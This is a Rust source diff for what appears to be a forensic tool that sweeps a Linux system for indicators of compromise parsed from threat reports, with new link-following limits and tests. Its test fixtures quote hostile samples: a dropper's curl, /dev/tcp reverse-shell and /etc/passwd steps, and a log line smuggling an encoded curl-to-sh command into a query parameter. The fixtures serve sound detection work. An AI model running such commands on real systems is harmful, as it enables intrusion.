-            let l = without_colours(l.trim_start_matches('\0'));
-            for i in self.search.texts.in_line(&l) {
-                self.here.entry(i).or_insert_with(|| (at, 0, if self.passwords { NAMED.into() } else { told(&l, self.sql) })).1 += 1;
+            let l = l.trim_start_matches('\0');
+            for i in self.search.texts.in_line(l) {
+                let what = || match &self.logins {
+                    Some(what) if l.contains('\0') => what.clone(),
+                    _ if self.passwords => NAMED.into(),
+                    _ => told(&without_sequences(l), self.sql),
+                };
+                self.here.entry(i).or_insert_with(|| (at, 0, what())).1 += 1;
             }
         }
     }
@@ -1493,7 +1684,8 @@ impl<'s> Lines<'s> {
     fn end(self, p: &Path, f: &mut Vec<Match>) -> usize {
         // a log names what others tried; a configuration, a history or a job is this machine's own doing
         let level = if self.log { Level::Review } else { Level::Alert };
-        f.extend(self.here.into_iter().map(|(i, (at, n, l))| found(i, format!("{}:{at}", shown(self.search.root, p)), &several(n, "lines, the first", &l), level)));
+        let file = shown(self.search.root, p);
+        f.extend(self.here.into_iter().map(|(i, (at, n, l))| if self.logins.as_ref() == Some(&l) { found(i, file.clone(), &l, level) } else { found(i, format!("{file}:{at}"), &several(n, "lines, the first", &l), level) }));
         self.searches
     }
 }
@@ -1597,34 +1789,49 @@ impl<'a> Search<'a> {
     /// Whether another place has what is at `p`: one that is searched for text, if that is asked, or any. The
     /// directories above a place count too, as the rest of what is in them isn't searched either.
     fn covered(&self, p: &Path, text: bool) -> bool {
-        self.places.iter().filter(|x| x.look != Look::Top).any(|x| p.starts_with(&x.dir) && (!text || matches!(x.look, Look::Both | Look::Logs)) || x.dir.starts_with(p))
+        self.places.iter().filter(|x| x.look != Look::Top).any(|x| (!text || matches!(x.look, Look::Both | Look::Logs)) && (p.starts_with(&x.dir) || p.starts_with(&x.path)) || x.dir.starts_with(p))
     }
 
     /// What a link in a place leads to, where that has to be looked at with the place, for its `text` or for
     /// the rest: not what has a place of its own, nor the headers that a kernel's modules link to, nor a
     /// directory where nothing `below` counts. Where anybody can make links only what stays in the home or the
-    /// directory is followed: whose files the others are, the link's owner has no say in.
-    fn through(&self, place: &Place, link: &Path, text: bool, below: bool) -> Option<(PathBuf, std::fs::Metadata)> {
+    /// directory is followed: whose files the others are, the link's owner has no say in. `links` counts those
+    /// whose target doesn't tell; of them a place has a share, as of all that costs time.
+    fn through(&self, place: &Place, link: &Path, text: bool, below: bool, links: &mut usize) -> Option<(PathBuf, std::fs::Metadata)> {
+        let out = |p: &Path| place.within.as_ref().is_some_and(|w| !p.starts_with(w));
+        // (of what is outside nothing is searched for this link's sake)
+        let searched = |p: &Path| self.covered(p, text && !out(p));
         let to = std::fs::read_link(link).ok()?;
-        // most lead to a neighbour, which its name says already
-        let mut near = link.parent()?.to_path_buf();
-        for c in to.components() {
-            match c {
-                std::path::Component::RootDir => near = "/".into(),
-                std::path::Component::ParentDir => { near.pop(); }
-                std::path::Component::Normal(n) => near.push(n),
-                _ => {}
-            }
+        // most lead to a neighbour, which its text says already; not that of one that goes up again from a name
+        // (x/../y), as that can be a link too
+        let dir = link.parent()?;
+        let (mut near, mut rest) = (dir.to_path_buf(), to.components());
+        while let Some(Component::ParentDir) = rest.clone().next() {
+            rest.next();
+            near.pop();
         }
-        if near != self.root.0 && self.covered(&near, text) {
+        near.push(rest.as_path());
+        if to.as_os_str().len() <= WAY && !rest.any(|c| c == Component::ParentDir) && searched(&near) {
             return None;
         }
-        let at = real(self.root, link).filter(|p| !p.starts_with(self.root.p("/usr/src")) && !self.covered(p, text))?;
-        let m = std::fs::symlink_metadata(&at).ok().filter(|m| m.is_file() || below && m.is_dir())?;
-        if place.within.as_ref().is_some_and(|w| !at.starts_with(w)) {
-            if !self.covered(&at, false) {
-                Missed::one(&mut self.missed().links, || shown(self.root, link));
+        *links += 1;
+        if *links > place.links {
+            return None;
+        }
+        let missed = || Missed::one(&mut self.missed().links, || shown(self.root, link));
+        let at = match follow(dir.into(), Path::new(link.file_name()?)) {
+            Ok(at) => at,
+            Err(e) => {
+                if !Missed::is_gone(&e) {
+                    missed();
+                }
+                return None;
             }
+        };
+        let at = in_system(self.root, &at).filter(|p| !p.starts_with(self.root.p("/usr/src")) && !searched(p))?;
+        let m = std::fs::symlink_metadata(&at).ok().filter(|m| m.is_file() || below && m.is_dir())?;
+        if out(&at) {
+            missed();
             return None;
         }
         Some((at, m))
@@ -1632,15 +1839,15 @@ impl<'a> Search<'a> {
 
     /// The files of a place that have to be read, those with nothing in them left out; None when it isn't there
     /// or another place had it. `each` sees every name. Of what is left out it is what lies deepest. A file with
-    /// several names is in the list once, and so is a directory that two places have (`seen`).
-    fn walk(&self, place: &Place, seen: &mut HashSet<(u64, u64)>, each: &mut dyn FnMut(&Path)) -> Option<Vec<Entry>> {
+    /// several names is read once, and so is a directory that two places have (`seen`).
+    fn walk(&self, place: &Place, seen: &mut Seen, each: &mut dyn FnMut(&Path)) -> Option<Vec<Entry>> {
         use std::os::unix::fs::DirEntryExt;
         // the names' own length counts too: a path can have 4096 bytes
         const LENGTH: usize = 256;
-        let (sums, text) = (!self.sums.is_empty() && place.look != Look::Logs, !self.texts.list.is_empty());
+        let (with_sums, with_text) = (!self.sums.is_empty() && place.look != Look::Logs, !self.texts.list.is_empty());
         // (a home's text is right in it)
         let below = match place.look { Look::Top => false, Look::Home => self.programs(), _ => true };
-        let (mut out, mut n, mut held, mut had) = (Vec::new(), 0, 0, false);
+        let (mut out, mut n, mut held, mut links, mut had) = (Vec::new(), 0, 0, 0, false);
         let mut todo = VecDeque::from([place.dir.clone()]);
         'walk: while let Some(dir) = todo.pop_front() {
             let list = std::fs::symlink_metadata(&dir).and_then(|m| {
@@ -1648,9 +1855,11 @@ impl<'a> Search<'a> {
                 if m.is_symlink() && dir.exists() {
                     self.missed().cut.push(format!("{}: a link that isn't followed", shown(self.root, &dir)));
                 }
-                if m.is_dir() && seen.insert((m.dev(), m.ino())) { std::fs::read_dir(&dir).map(Some) } else { Ok(None) }
+                let still = if m.is_dir() { still(seen, &m, with_text && place.has_texts(&dir)) } else { (false, false) };
+                if still == (false, false) { Ok(None) } else { std::fs::read_dir(&dir).map(|l| Some((l, still))) }
             });
-            let list = match list {
+            // (a second time only for the text)
+            let (list, (names, texts)) = match list {
                 Ok(Some(l)) => l,
                 Ok(None) => continue,
                 Err(e) => {
@@ -1659,6 +1868,7 @@ impl<'a> Search<'a> {
                 }
             };
             had = true;
+            let sums = with_sums && names;
             // in the order of their inodes, which is about that on the disk
             let mut list: Vec<_> = list.take(place.names - n + 1).collect();
             list.sort_by_key(|e| e.as_ref().map_or(0, DirEntryExt::ino));
@@ -1685,20 +1895,24 @@ impl<'a> Search<'a> {
                 if !t.is_file() && !t.is_symlink() {
                     continue;
                 }
-                each(&p);
-                let text = text && place.has_text(&p);
+                if names {
+                    each(&p);
+                }
+                let text = texts && place.is_text(&p);
                 let (p, m) = if t.is_symlink() {
                     // (nothing is asked of what is behind it: a home's other files, for a text)
-                    if !text && (!self.programs() || place.look == Look::Logs) {
+                    if !text && (!names || !self.programs() || place.look == Look::Logs) {
                         continue;
                     }
-                    match self.through(place, &p, text, below) {
+                    match self.through(place, &p, text, below, &mut links) {
                         Some((at, m)) if m.is_dir() => {
                             todo.push_back(at);
                             continue;
                         }
                         Some((at, m)) => {
-                            each(&at);
+                            if names {
+                                each(&at);
+                            }
                             (at, m)
                         }
                         None => continue,
@@ -1714,11 +1928,16 @@ impl<'a> Search<'a> {
                 } else {
                     continue;
                 };
-                let id = (m.dev(), m.ino());
-                if (sums || text) && m.is_file() && m.len() > 0 && (m.nlink() < 2 && !t.is_symlink() || seen.insert(id)) {
-                    out.push(Entry { len: m.len(), id, path: p, text });
+                if (sums || text) && m.is_file() && m.len() > 0 {
+                    let (first, text) = if m.nlink() < 2 && !t.is_symlink() { (true, text) } else { still(seen, &m, text) };
+                    if sums && first || text {
+                        out.push(Entry { len: m.len(), id: (m.dev(), m.ino()), path: p, sums: sums && first, text });
+                    }
                 }
             }
+        }
+        if links > place.links {
+            self.missed().cut.push(format!("{}: {} links, past the {} followed there", shown(self.root, &place.dir), links - place.links, place.links));
         }
         // in the order on the disk, but the large ones first, so that nobody waits for the last of them; where
         // the share doesn't do for all, the smallest first, so that a few large ones don't use it up
@@ -1738,7 +1957,7 @@ impl<'a> Search<'a> {
     /// The files of every place: `name` says what is found by a name.
     fn files(&self, s: &mut Sweep, name: &dyn Fn(&Indicator, String) -> Match) {
         let (mut n, mut texts, mut searches) = (0, 0, 0);
-        let mut seen = HashSet::new();
+        let mut seen = Seen::new();
         let (mut for_programs, mut for_text): (Vec<&str>, Vec<&str>) = (Vec::new(), Vec::new());
         for place in &self.places {
             let programs = self.programs() && place.look != Look::Logs;
@@ -1786,7 +2005,7 @@ impl<'a> Search<'a> {
     fn look(&self, place: &Place, e: &Entry, f: &mut Finds) -> io::Result<()> {
         let Finds { matches, texts, searches, room } = f;
         let mut text = e.text && !self.own.contains(&e.id);
-        let mut sums = !self.sums.is_empty() && place.look != Look::Logs;
+        let mut sums = e.sums;
         let mut hit = |v: &[&Indicator]| matches.extend(v.iter().map(|i| found(i, shown(self.root, &e.path), "a file with this checksum", Level::Alert)));
         if sums && let Some(v) = self.ran.get(&e.id) {
             hit(v);
@@ -1876,9 +2095,8 @@ impl<'a> Search<'a> {
                 }
                 let l = String::from_utf8_lossy(l);
                 if !logged_search(&l) {
-                    let l = without_colours(&l);
                     for i in self.texts.in_line(&l) {
-                        by.entry(i).or_insert_with(|| (0, told(&l, false))).0 += 1;
+                        by.entry(i).or_insert_with(|| (0, told(&without_sequences(&l), false))).0 += 1;
                     }
                 }
             }
@@ -1899,6 +2117,9 @@ impl<'a> Search<'a> {
         s.looked.push(("journal entries".into(), n, String::new()));
     }
 }
+
+/// What a find says of a package's file.
+const NOT_IN_TEXTS: &str = "so texts that name it aren't listed";
 
 /// Look for what is wanted, everywhere. What a package installed here is looked for like anything else, as a
 /// package can be the intruder's: it is a find to review, with the package's name. Only the texts aren't
@@ -1922,7 +2143,7 @@ pub fn sweep(ctx: &Ctx, want: Wanted) -> Sweep {
         };
         for p in paths.into_iter().filter(|p| std::fs::symlink_metadata(super::file::on_disk(root, p)).is_ok()) {
             if let Some(pkg) = package_of(ctx, &p) {
-                s.matches.push(found(i, p, &format!("this path is here; the package {pkg} installed it, so texts that name it aren't listed"), Level::Review));
+                s.matches.push(found(i, p, &format!("this path is here; the package {pkg} installed it, {NOT_IN_TEXTS}"), Level::Review));
                 in_texts.retain(|x| x != i);
             } else {
                 s.matches.push(found(i, p, "this path is here", Level::Alert));
@@ -1941,7 +2162,7 @@ pub fn sweep(ctx: &Ctx, want: Wanted) -> Sweep {
         which: [Kind::Md5, Kind::Sha1, Kind::Sha256].map(|k| sums.values().any(|i| i.kind == k)),
         sums,
         names: list.iter().filter(|i| i.kind == Kind::Name).map(|i| (i.value.to_ascii_lowercase(), i)).collect(),
-        texts: Texts::of(in_texts),
+        texts: Texts::of(in_texts, homes.iter().map(|h| shown(root, h)).chain(super::homes(root)).collect()),
         homes,
         places,
         source: &source,
@@ -1960,14 +2181,15 @@ pub fn sweep(ctx: &Ctx, want: Wanted) -> Sweep {
     }
     search.files(&mut s, &|i, p| {
         let pkg = theirs.contains_key(&i.value.to_ascii_lowercase()).then(|| package_of(ctx, &p)).flatten();
-        let whose = pkg.map_or(String::new(), |pkg| format!("; the package {pkg} installed it, so texts that name it aren't listed"));
+        let whose = pkg.map_or(String::new(), |pkg| format!("; the package {pkg} installed it, {NOT_IN_TEXTS}"));
         found(i, p, &format!("a file with this name{whose}"), Level::Review)
     });
     if !search.texts.list.is_empty() && root.is_real() && ctx.have("journalctl") && ["/var/log/journal", "/run/log/journal"].iter().any(|d| !root.list(d).is_empty()) {
         search.journal(&mut s);
     }
     for (name, pkg) in &theirs {
-        if let Some(i) = search.names.get(name).filter(|i| !s.matches.iter().any(|m| m.indicator == ***i)) {
+        // (unless a find says so)
+        if let Some(i) = search.names.get(name).filter(|i| !s.matches.iter().any(|m| m.indicator == ***i && m.what.contains(NOT_IN_TEXTS))) {
             ordinary.insert(i.value.clone(), format!("in texts, as the package {pkg} has a file of this name: give the whole path to look for one"));
         }
     }
@@ -1993,7 +2215,7 @@ mod tests {
     }
 
     fn texts(t: &str) -> Texts {
-        Texts::of(parse(t).list.into_iter().collect())
+        Texts::of(parse(t).list.into_iter().collect(), vec!["/var/www".into()])
     }
 
     #[test]
@@ -2197,6 +2419,113 @@ mod tests {
         // the text of the review that brought this up
         let got = ind("The dropper runs curl hxxp://evil[.]example/a > /dev/null, writes to /dev/tcp/203.0.113.9/443 with /bin/bash and adds a user to /etc/passwd. C2: panel[.]example-bad[.]com/gate.php and panel2.example-bad.com:8443");
         assert_eq!(got.iter().map(|(_, v)| v.as_str()).collect::<Vec<_>>(), ["203.0.113.9", "evil.example", "panel.example-bad.com", "panel2.example-bad.com", "http://evil.example/a", "panel.example-bad.com/gate.php"]);
+    }
+
+    /// The lines of real reports: what is looked for of each, and what is named as left out. What somebody has in
+    /// brackets, behind a scheme, alone on a line or in a cell, or as the value of a key is meant; a word in a
+    /// sentence, in quotes or not, and a key are only words.
+    #[test]
+    fn how_a_report_is_read() {
+        let table: &[(&str, &[&str], &[&str])] = &[
+            // the sentences of an advisory
+            ("The intruder cleans \"access.log\" and 'error.log' afterwards, and 'cron.service' restarts.", &[], &["access.log", "cron.service", "error.log"]),
+            ("The file \"payload.dat\" was dropped next to \"loader.dat\" and `os.path`.", &["payload.dat"], &["loader.dat", "os.path"]),
+            ("It calls 'asyncio.run' from \u{201c}main.py\u{201d} and the site \"evil.run\": it answers.", &[], &["asyncio.run", "evil.run", "main.py"]),
+            ("\"access.log\", \"error.log\", \"mail.log\" and `syslog.conf` are emptied.", &[], &["access.log", "error.log", "mail.log", "syslog.conf"]),
+            ("He said: \"access.log\" is empty, see <code>error.log</code>, `mail.log`,`kern.log`", &[], &["access.log", "error.log", "kern.log", "mail.log"]),
+            ("The dropper was saved as ~/run.sh and asks evil-bank[.]com or hxxp://evil[.]run/a.", &["evil-bank.com", "evil.run", "http://evil.run/a", "~/run.sh"], &[]),
+            ("this file: nginx.conf, or C2: 203.0.113.250, version 1.2.3.4", &["203.0.113.250"], &["1.2.3.4", "nginx.conf"]),
+            ("Note: \"nginx.conf\"", &[], &["nginx.conf"]),
+            ("Log: access.log", &[], &["access.log"]),
+            ("Summary", &[], &[]),
+            ("IOCs:", &[], &[]),
+            ("QmFzZTY0IGlzIG5vdCBhbiBpbmRpY2F0b3IgYXQgYWxsLCBvbmx5IGEgbGluZQ==", &[], &[]),
+            ("seen at evil[.]12 once", &[], &["evil.12"]),
+            // Windows, and JSON
+            ("The dropper is \"D:\\backup\\run.exe\" or \"C:\\nc.exe\" there", &["nc.exe", "run.exe"], &[]),
+            ("\"D:\\backup\\run.exe\"", &["run.exe"], &[]),
+            ("then \"%TEMP%\\run.exe\" starts", &["run.exe"], &[]),
+            ("{\"path\":\"D:\\\\backup\\\\run.exe\"}", &["run.exe"], &[]),
+            // (either can be meant)
+            ("The dropper is \"tmp\\nc.exe\" there", &["c.exe", "nc.exe"], &[]),
+            // a table of Markdown, and one of HTML
+            ("| `evil-bank.live` | C2 |", &["evil-bank.live"], &[]),
+            ("| `5.2.3.4` | C2 |", &["5.2.3.4"], &[]),
+            ("| **evil.live** | **`evil.run`** | \"payload.dat\" |", &["evil.live", "evil.run", "payload.dat"], &[]),
+            ("| C2 | evil.live<br>evil.run | it cleans `access.log` |", &["evil.live", "evil.run"], &["access.log"]),
+            ("<tr><td>evil.live</td><td><code>evil.run</code></td><td>C2 server</td></tr>", &["evil.live", "evil.run"], &[]),
+            // CSV
+            ("evil.run,domain,C2 of the intruder", &["evil.run"], &[]),
+            ("\"evil.run\",\"domain\",\"C2 of the intruder\"", &["evil.run"], &[]),
+            ("7,\"5.2.3.4\",\"payload.dat\"", &["5.2.3.4", "payload.dat"], &[]),
+            // patterns of STIX, by themselves and in JSON
+            ("[domain-name:value = 'evil-bank.sbs' AND ipv4-addr:value = \"5.2.3.4\"]", &["5.2.3.4", "evil-bank.sbs"], &[]),
+            ("[file:name = 'payload.dat' AND file:parent_directory_ref.path = '/tmp/.x']", &["/tmp/.x", "payload.dat"], &[]),
+            ("  \"pattern\": \"[file:name = 'evil.dat']\",", &["evil.dat"], &[]),
+            ("{\"pattern\":\"[file:name = \\\"evil.dat\\\"]\"}", &["evil.dat"], &[]),
+            // JSON, also in JSON, and the text in it
+            ("{\"indicator\":\"evil.live\",\"type\":\"domain\",\"file\": \"payload.dat\"}", &["evil.live", "payload.dat"], &[]),
+            ("{\"iocs\": [\"evil.run\", \"evil.live\", \"evil.host\"], \"count\": 3}", &["evil.host", "evil.live", "evil.run"], &[]),
+            ("{\"message\":\"{\\\"ioc\\\":\\\"evil.run\\\",\\\"names\\\":[\\\"payload.dat\\\"]}\"}", &["evil.run", "payload.dat"], &[]),
+            ("{\"text\":\"It cleans \\\"access.log\\\", \\\"cron.service\\\", \\\"error.log\\\" and\\nevil.com\"}", &["evil.com"], &["access.log", "cron.service", "error.log"]),
+            ("{\"host.name\": \"web01\", \"hosts\": {\"user.id\": 7}}", &[], &["host.name", "user.id"]),
+            ("  \"host.name\": {", &[], &["host.name"]),
+            ("  \"evil.run\", \"evil.live\"],", &["evil.live", "evil.run"], &[]),
+            // YAML, settings and rules
+            ("  - value: evil.run", &["evil.run"], &[]),
+            ("name: 'payload.dat'  # seen in May", &["payload.dat"], &[]),
+            ("iocs: [\"evil.run\", \"evil.live\", \"evil.host\"]", &["evil.host", "evil.live", "evil.run"], &[]),
+            ("server = \"evil.run\"", &["evil.run"], &[]),
+            ("$c2 = \"evil.run\" ascii wide", &["evil.run"], &[]),
+            ("alert dns any any -> any any (msg:\"a word\"; content:\"evil.run\"; nocase; sid:1;)", &["evil.run"], &[]),
+            ("[domain-name:value IN ('evil.run', 'evil.live') OR file:name LIKE 'payload.dat']", &["evil.live", "evil.run", "payload.dat"], &[]),
+            // a plain list
+            ("evil.run", &["evil.run"], &[]),
+            ("- `evil.run`", &["evil.run"], &[]),
+            ("10. evil.run", &["evil.run"], &[]),
+            ("- evil.run  # seen in May", &["evil.run"], &[]),
+            ("- **Domain:** `evil.run`", &["evil.run"], &[]),
+            ("- **File:** `payload.dat`", &["payload.dat"], &[]),
+            ("Files: payload.dat, loader.dat", &["loader.dat", "payload.dat"], &[]),
+            ("File name: payload.dat", &[], &["payload.dat"]),
+        ];
+        assert!(table.len() >= 40);
+        for (line, want, left) in table {
+            let p = parse(&format!("A report\n{line}"));
+            let list: BTreeSet<&str> = p.list.iter().map(|i| i.value.as_str()).collect();
+            assert_eq!(list.into_iter().collect::<Vec<_>>(), *want, "{line}");
+            assert_eq!(p.ordinary.keys().collect::<Vec<_>>(), *left, "{line}");
+        }
+        // the same word in a sentence and on a line of its own is looked for, and nothing else is said of it
+        let p = parse("it asks evil.run\nevil.run\nQmFzZTY0");
+        assert!(p.list.len() == 1 && p.ordinary.is_empty(), "{p:?}");
+        // a long word is shown by its start
+        assert!(parse(&format!("/tmp/{}*", "x".repeat(3000))).ordinary.keys().all(|w| w.chars().count() == 120));
+    }
+
+    /// A report's sentences, with a machine that has what Ubuntu and Fedora bring along: nothing is an alert.
+    #[test]
+    fn a_report_and_a_clean_machine() {
+        let (root, put) = tree("clean");
+        put("/etc/nginx/nginx.conf", b"http {\n\taccess_log /var/log/nginx/access.log;\n\terror_log /var/log/nginx/error.log;\n}\n");
+        put("/etc/logrotate.d/nginx", b"/var/log/nginx/access.log { daily }\n");
+        put("/etc/hosts.deny", b"# Example:    ALL: some.host.name, .some.domain\n#             ALL EXCEPT in.fingerd: other.host.name, .other.domain\n");
+        put("/etc/cron.d/site", b"0 3 * * * root /usr/local/bin/backup.sh\n5 * * * * app /opt/app/run.sh >> /var/log/cron.log\n");
+        put("/usr/lib/systemd/system/anacron.service", b"[Unit]\nAfter=cron.service sshd.service\n");
+        put("/opt/app/tool.py", b"import asyncio, os.path\nasyncio.run(main())\n");
+        put("/usr/local/bin/backup.sh", b"#!/bin/sh\ntar -C /chroot/bin/backup.sh\n");
+        put("/root/.bashrc", b"x\n");
+        let report = "Overview\n\nThe dropper was saved as ~/run.sh, later as $HOME/bin/backup.sh, and cleans \"access.log\", 'error.log' and \u{201c}cron.log\u{201d}.\n\
+            It replaces 'cron.service' and \"sshd.service\"; the loader calls 'asyncio.run' and \"os.path\".\n\
+            {\"host.name\": \"web01\",\n  \"host.name\": {\n\"log\":{\"text\":\"It cleans \\\"access.log\\\" afterwards\"}}\nC2: 203.0.113.250 and evil-bank[.]com\n";
+        let s = sweep(&Ctx::fake(root.clone(), Family::Other, &[]), parse(report));
+        // and the same machine once it was hit
+        put("/etc/cron.d/x", b"* * * * * al /home/al/run.sh\n");
+        let hit = sweep(&Ctx::fake(root.clone(), Family::Other, &[]), parse(report));
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert!(s.matches.is_empty() && s.indicators.len() == 4, "{:?} {:?}", s.matches, s.indicators);
+        assert_eq!(s.not_looked_for.iter().map(|(w, _)| w.as_str()).collect::<Vec<_>>(), ["access.log", "asyncio.run", "cron.log", "cron.service", "error.log", "host.name", "os.path", "sshd.service"]);
+        assert_eq!(places(&hit), ["/etc/cron.d/x:1"]);
     }
 
     /// Words of every text about a system, in a sentence as they stand in one: none of them is looked for.
@@ -2500,13 +2829,18 @@ mod tests {
         std::os::unix::fs::symlink("usr/bin", root.p("/sbin")).unwrap();
         std::os::unix::fs::symlink("tac", root.p("/usr/bin/kdevtmp")).unwrap();
         let s = sweep(&Ctx::fake(root.clone(), Family::Debian, &[]), typed(&["path", "/sbin/tac", "/usr/bin/kworkerd", "/usr/bin/kdevtmp", "/opt/evil-agent/run.bin", "helper.sh", "stage2.sh", "run.bin", "other.sh"]));
-        let _ = std::fs::remove_dir_all(&root.0);
         let m: Vec<(&str, Level, bool)> = s.matches.iter().map(|m| (m.place.as_str(), m.level, m.what.contains("; the package "))).collect();
         assert_eq!(m, [
             ("/usr/bin/kdevtmp", Level::Alert, false), ("/usr/bin/kworkerd", Level::Alert, false), ("/etc/x.conf:2", Level::Alert, false),
             ("/opt/evil-agent/run.bin", Level::Review, true), ("/sbin/tac", Level::Review, true), ("/opt/a/helper.sh", Level::Review, false), ("/usr/share/x/helper.sh", Level::Review, true), ("/opt/evil-agent/run.bin", Level::Review, true), ("/opt/a/stage2.sh", Level::Review, false),
         ]);
         assert!(s.matches[3].what.starts_with("this path is here; the package evil-agent installed it"));
+        // (another file of that name is no reason to say nothing of the texts)
+        std::fs::remove_file(root.p("/opt/evil-agent/run.bin")).unwrap();
+        put("/opt/zz/run.bin", b"x");
+        let other = sweep(&Ctx::fake(root.clone(), Family::Debian, &[]), typed(&["run.bin"]));
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert!(places(&other) == ["/opt/zz/run.bin"] && other.answer()[0].starts_with("not looked for: run.bin (in texts, as the package evil-agent has"), "{:?}", other.answer());
         assert_eq!(s.not_looked_for.iter().map(|(w, _)| w.as_str()).collect::<Vec<_>>(), ["other.sh"]);
         assert!(s.answer()[0].starts_with("not looked for: other.sh (in texts, as the package coreutils"), "{:?}", s.answer());
     }
@@ -2590,22 +2924,108 @@ mod tests {
         let left = s.left_out.join("; ");
         let _ = std::fs::remove_dir_all(&root.0);
         assert_eq!(places(&s), ["/data/html/evilx.php", "/data/html/evilx.php", "/data/html/i.php:1", "/data/one.conf:1", "/data/secret:1", "/home/bo/dotfiles/bashrc:1", "/home/bo/dotfiles/x.service:1", "/usr/share/x/x.conf:1"]);
-        assert_eq!(left, "3 links in homes and temporary directories that aren't followed (the first: /tmp/a)");
+        assert_eq!(left, "3 links that aren't followed (the first: /tmp/a)");
     }
 
-    /// What stands in front of a name in a log isn't part of it when it is an escape or a colour; a line with a
+    /// A link costs little, however it is made, and a place follows only so many: what is over that is said, and
+    /// the other places have theirs. What leads to a place that is searched anyway isn't counted.
+    #[test]
+    fn links_that_cost_time() {
+        use std::os::unix::fs::symlink;
+        let (root, put) = tree("many-links");
+        put("/data/b.conf", b"ask evil-host.net\n");
+        put("/etc/x.conf", b"x\n");
+        std::fs::create_dir_all(root.p("/tmp/d")).unwrap();
+        std::fs::create_dir_all(root.p("/etc/links")).unwrap();
+        let data = root.p("/data/b.conf");
+        for i in 0..5 * LINKS {
+            symlink("d/../../data/b.conf", root.p(&format!("/tmp/l{i}"))).unwrap();
+            symlink("../etc/x.conf", root.p(&format!("/tmp/near{i}"))).unwrap();
+            symlink("../x.conf", root.p(&format!("/etc/links/near{i}"))).unwrap();
+        }
+        symlink(&data, root.p("/etc/links/b.conf")).unwrap();
+        // one behind the other, a target of 4 KB, and one that leads to itself, which hides nothing
+        put("/opt/x", b"x");
+        for i in 0..ON_THE_WAY {
+            symlink(if i == 0 { data.clone() } else { format!("c{}", i - 1).into() }, root.p(&format!("/opt/c{i}"))).unwrap();
+        }
+        symlink(format!("{}opt/c9", "../".repeat(1300)), root.p("/srv")).unwrap();
+        put("/var/www/x", b"x");
+        symlink(format!("{}../../data/b.conf", "./".repeat(1300)), root.p("/var/www/long")).unwrap();
+        symlink("loop", root.p("/var/www/loop")).unwrap();
+        symlink(root.p("/var/www/b"), root.p("/var/www/a")).unwrap();
+        symlink("a", root.p("/var/www/b")).unwrap();
+        let to = |p: &str| follow("/".into(), &root.p(p)).map_err(|e| e.raw_os_error().unwrap());
+        let ways = [to("/opt/c9"), to(&format!("/opt/c{}", ON_THE_WAY - 1)), to("/var/www/long"), to("/var/www/loop"), to("/var/www/a"), to("/tmp/l1")];
+        let s = sweep(&Ctx::fake(root.clone(), Family::Other, &[]), parse("evil-host.net"));
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert_eq!(ways, [Ok(data.clone()), Err(libc::ELOOP), Err(libc::ELOOP), Err(libc::ENOENT), Err(libc::ENOENT), Ok(data)]);
+        assert_eq!(places(&s), ["/data/b.conf:1"]);
+        // (/var/www/long, and as many of /tmp as are looked behind)
+        assert_eq!(s.left_out[0], format!("/tmp: {} links, past the {LINKS} followed there", 4 * LINKS));
+        assert!(s.left_out.len() == 2 && s.left_out[1].starts_with(&format!("{} links that aren't followed (the first: ", LINKS + 1)), "{:?}", s.left_out);
+    }
+
+    /// What is found of one indicator doesn't hang on the others: a directory or a file that was looked at for a
+    /// name and a checksum is looked at again for a text, by its other name.
+    #[test]
+    fn an_answer_that_doesn_t_hang_on_the_others() {
+        let (root, put) = tree("apart");
+        put("/usr/lib/cgi-bin/sub/t.cgi", b"#!/bin/sh\ncurl evil-cgi.net\n");
+        put("/usr/lib/x/one.conf", b"ask evil-cgi.net\n");
+        put("/usr/lib/x/two.conf", b"from evil-cgi.net\n");
+        put("/usr/lib/cgi-bin/test", b"test");
+        put("/var/www/i.html", b"x");
+        put("/etc/x", b"x");
+        std::os::unix::fs::symlink("../../usr/lib/cgi-bin", root.p("/var/www/cgi-bin")).unwrap();
+        std::os::unix::fs::symlink("../usr/lib/x/one.conf", root.p("/etc/one.conf")).unwrap();
+        std::fs::hard_link(root.p("/usr/lib/x/two.conf"), root.p("/etc/two.conf")).unwrap();
+        let look = |t: &str| sweep(&Ctx::fake(root.clone(), Family::Other, &[]), parse(t));
+        let (alone, with_name, with_sum, all) = (look("evil-cgi.net"), look("evil-cgi.net loader.elf"), look(&format!("evil-cgi.net {TEST}")), look(&format!("evil-cgi.net loader.elf {TEST}\ntest")));
+        let _ = std::fs::remove_dir_all(&root.0);
+        let texts = ["/etc/two.conf:1", "/usr/lib/cgi-bin/sub/t.cgi:2", "/usr/lib/x/one.conf:1"];
+        assert_eq!(places(&alone), texts);
+        assert_eq!(places(&with_name), texts);
+        assert_eq!(places(&with_sum), ["/etc/two.conf:1", "/usr/lib/cgi-bin/sub/t.cgi:2", "/usr/lib/cgi-bin/test", "/usr/lib/x/one.conf:1"]);
+        assert_eq!(places(&all).len(), 4, "{:?}", places(&all));
+        // (a second look counts no file twice)
+        assert_eq!((with_name.looked[0].1, with_sum.looked[0].1), (10, 10), "{:?}", with_name.looked);
+    }
+
+    /// A login record is no line of text: what is shown says where to look, and not the bytes of the file.
+    #[test]
+    fn login_records_are_named() {
+        let (root, put) = tree("records");
+        let mut record = vec![0u8; 384];
+        record[0] = 7;
+        record[44..46].copy_from_slice(b"al");
+        record[76..89].copy_from_slice(b"198.51.100.77");
+        put("/var/log/wtmp", &record.repeat(3));
+        put("/var/log/btmp-20261201", &record);
+        put("/var/log/wtmp.txt", b"al came from 198.51.100.77\n");
+        let s = sweep(&Ctx::fake(root.clone(), Family::Other, &[]), parse("198.51.100.77"));
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert_eq!(s.matches.iter().map(|m| (m.place.as_str(), m.what.as_str())).collect::<Vec<_>>(), [
+            ("/var/log/btmp-20261201", "a login record names it: `last -f /var/log/btmp-20261201` shows who and when"),
+            ("/var/log/wtmp", "a login record names it: `last -f /var/log/wtmp` shows who and when"),
+            ("/var/log/wtmp.txt:1", "al came from 198.51.100.77"),
+        ]);
+    }
+
+    /// What stands in front of a name in a log isn't part of it when it is an escape, a colour or another word to
+    /// a terminal; a line with a
     /// control character is searched like any other, in the journal as well.
     #[test]
     fn names_behind_escapes_and_colours() {
         let t = texts("evil-pp.net 203.0.113.88");
-        let hit = |l: &str| t.in_line(&without_colours(l)).iter().map(|i| i.value.clone()).collect::<Vec<_>>();
-        for l in ["GET /ping?host=%3Bcurl%20http%3A%2F%2F203.0.113.88%2Fa.sh%7Csh", "a%0a203.0.113.88", "%3D203.0.113.88", "\\x22203.0.113.88\\x22", "\x1b[1;32m203.0.113.88\x1b[0m", "to 203.0.113.88 \x01 x"] {
